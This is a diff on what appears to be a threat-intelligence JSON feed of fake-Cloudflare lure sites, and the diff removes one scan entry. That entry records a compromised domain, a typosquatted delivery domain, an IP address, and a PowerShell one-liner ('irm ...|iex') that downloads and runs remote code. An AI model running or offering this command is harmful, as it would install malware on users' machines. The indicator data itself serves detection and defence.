@@ -8013,24 +8013,5 @@
     ],
     "ReportId": "cmxf00957000e0omlyp4e670t",
     "ScannedAt": "2026-12-08T17:53:51.402000+00:00"
-  },
-  {
-    "UrlDomain": "bayspringsproductions.com",
-    "DeliveryUrl": [
-      "cloflare-codes.beer"
-    ],
-    "PayloadUrl": [
-      "https://cloflare-codes.beer/9f3b2eecd5069013"
-    ],
-    "IP": [
-      "216.57.225.90"
-    ],
-    "Related": [],
-    "Payload": "irm 'cloflare-codes.beer/9f3b2eecd5069013'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://cloflare-codes.beer/9f3b2eecd5069013"
-    ],
-    "ReportId": "cmxewes7c06nd0omll7reavod",
-    "ScannedAt": "2026-12-08T16:13:10.887000+00:00"
   }
 ]
